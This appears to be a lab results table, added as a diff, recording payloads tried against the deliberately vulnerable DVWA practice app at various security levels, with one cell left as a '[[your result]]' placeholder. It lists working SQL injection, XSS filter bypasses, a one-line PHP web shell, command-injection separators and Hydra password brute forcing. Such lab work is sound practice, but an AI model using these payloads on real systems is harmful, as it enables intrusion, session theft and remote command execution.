@@ -1,0 +1,18 @@
+Payload | Vulnerability | DVWA Level | Result
+' | SQL Injection | Low | HTTP 500 error, query broken
+1' OR '1'='1 | SQL Injection | Low | Returned all 5 users instead of one
+1' ORDER BY 2-- - | SQL Injection | Low | No error, one row returned (at least 2 columns)
+1' ORDER BY 3-- - | SQL Injection | Low | [[your result]]
+1' UNION SELECT version(), database()-- - | SQL Injection | Low | Returned DB version and name
+1 UNION SELECT version(), database()-- - | SQL Injection | Medium | Normal page, no confirmed bypass
+<script>alert("You are hacked!")</script> | XSS Reflected | Low | Dialog box displayed
+<script>alert("You are hacked!")</script> | XSS Reflected | Medium | Stripped, printed as plain text
+<img src=x onerror="alert('You are hacked!')"> | XSS Reflected | Medium | Bypassed filter, dialog fired
+<script>alert(document.cookie)</script> | XSS Stored | Low | Persisted and fired on every reload
+shell.php (<?php system($_GET["cmd"]); ?>) | Unrestricted File Upload | Low | Uploaded, executed id as www-data
+127.0.0.1; whoami | Command Injection | Low | Returned www-data
+127.0.0.1; uname -a | Command Injection | Low | Returned kernel and hostname info
+127.0.0.1; whoami | Command Injection | Medium | No output, separator blocked
+127.0.0.1 | whoami | Command Injection | Medium | Bypassed filter, returned www-data
+127.0.0.1 || whoami | Command Injection | Medium | No bypass (|| only runs second command on failure)
+rockyou.txt via Hydra | Brute Force | Low | Valid admin password recovered, no lockout
